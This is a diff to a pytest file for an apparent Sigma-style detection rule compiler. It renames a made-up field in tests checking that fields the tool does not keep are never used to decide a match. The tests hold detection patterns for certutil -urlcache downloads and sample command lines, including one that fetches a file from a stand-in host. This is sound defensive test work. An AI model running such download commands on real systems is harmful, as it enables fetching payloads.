@@ -327,39 +327,40 @@ def test_cloudtrail_field_names(case: CaseStore) -> None:
 
 
 def test_a_field_tracewright_does_not_keep_never_decides_a_match(case: CaseStore) -> None:
+    # The field name is made up, so it stays unknown as the kept fields grow.
     # In a filter it can only suppress: rows where it would decide the outcome are dropped,
     # and rows the known part of the filter already rules out still match.
     filtered = _rule(
         {
             "selection": {"CommandLine|contains": "urlcache"},
-            "filter": {"Image|endswith": "\\certutil.exe", "FileVersion|contains": "10.0"},
+            "filter": {"Image|endswith": "\\certutil.exe", "ExampleUnkeptField|contains": "10.0"},
             "condition": "selection and not filter",
         }
     )
-    assert compile_rule(filtered).unknown_fields == ["FileVersion"]
+    assert compile_rule(filtered).unknown_fields == ["ExampleUnkeptField"]
     assert _matches(case, filtered) == ["renamed.exe -urlcache -f http://files.example/c.txt c.txt"]
     # A filter that rests on it alone would drop every row, so such a rule is refused.
     filter_only = _rule(
         {
             "selection": {"CommandLine|contains": "urlcache"},
-            "filter": {"FileVersion|contains": "10.0"},
+            "filter": {"ExampleUnkeptField|contains": "10.0"},
             "condition": "selection and not filter",
         }
     )
-    with pytest.raises(RuleError, match="FileVersion"):
+    with pytest.raises(RuleError, match="ExampleUnkeptField"):
         compile_rule(filter_only)
     # Beside a field it does keep, the known half still matches.
     either = _rule(
         {
             "selection_known": {"CommandLine|contains": "whoami"},
-            "selection_unknown": {"FileVersion|contains": "10.0"},
+            "selection_unknown": {"ExampleUnkeptField|contains": "10.0"},
             "condition": "1 of selection_*",
         }
     )
     assert _matches(case, either) == ["whoami /all"]
     # A rule that could only match on such fields is refused.
-    only = _rule({"selection": {"FileVersion|contains": "10.0"}, "condition": "selection"})
-    with pytest.raises(RuleError, match="FileVersion"):
+    only = _rule({"selection": {"ExampleUnkeptField|contains": "10.0"}, "condition": "selection"})
+    with pytest.raises(RuleError, match="ExampleUnkeptField"):
         compile_rule(only)
 
 
